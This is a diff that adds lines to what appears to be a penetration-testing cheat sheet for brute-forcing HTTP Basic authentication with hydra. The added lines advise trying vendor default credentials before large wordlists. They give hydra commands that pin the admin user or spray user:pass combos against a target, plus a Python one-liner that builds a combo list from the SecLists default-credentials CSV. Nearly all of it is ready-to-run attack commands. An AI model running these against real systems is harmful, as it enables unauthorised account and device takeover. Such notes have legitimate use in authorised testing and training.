@@ -224,6 +224,14 @@ hydra -L users.txt -P pass.txt <TARGET> http-get /admin/
 # HTTP Basic Auth (HEAD — quieter)
 hydra -L users.txt -P pass.txt <TARGET> http-head /admin/
 
+# Defaults BEFORE rockyou. The 401 realm often names the product and account
+# ("Basic realm=... password for admin") → pin the user, brute the password only (quiet HEAD):
+hydra -l admin -P /usr/share/seclists/Passwords/Default-Credentials/default-passwords.txt <TARGET> http-head /
+# Combo spray (user:pass). *-betterdefaultpasslist.txt are -C-ready but per-service (no generic HTTP one);
+# the vendor CSV needs a real parser — awk breaks on quoted vendor names with commas:
+python3 -c "import csv;f=csv.reader(open('/usr/share/seclists/Passwords/Default-Credentials/default-passwords.csv'));next(f);[print((r[1]+':'+r[2]).replace('<BLANK>','')) for r in f if len(r)>=3]" > defcreds.txt
+hydra -C defcreds.txt <TARGET> http-get /
+
 # HTTPS Basic
 hydra -L users.txt -P pass.txt <TARGET> https-get /admin/ -s 443
 
